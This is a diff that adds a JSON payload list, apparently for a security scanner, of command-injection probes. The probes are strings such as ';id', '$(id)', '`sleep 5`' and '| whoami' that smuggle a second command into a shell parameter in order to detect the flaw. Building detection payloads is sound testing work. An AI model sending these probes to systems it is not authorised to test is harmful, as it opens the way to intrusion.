@@ -1,0 +1,28 @@
+{
+  "name": "Command injection probes",
+  "category": "rce",
+  "purpose": "Run a harmless extra command through a parameter passed to a shell.",
+  "values": [
+    ";id",
+    "| id",
+    "|| id",
+    "& id",
+    "&& id",
+    "`id`",
+    "$(id)",
+    ";id;",
+    "%0aid",
+    ";sleep 5",
+    "| sleep 5",
+    "$(sleep 5)",
+    "`sleep 5`",
+    "&& sleep 5",
+    ";ping -c 3 127.0.0.1",
+    "| whoami",
+    "%0a id %0a",
+    "';id;'",
+    "\";id;\"",
+    "& ping -n 3 127.0.0.1 &",
+    "| echo PHANTOMMARKER"
+  ]
+}
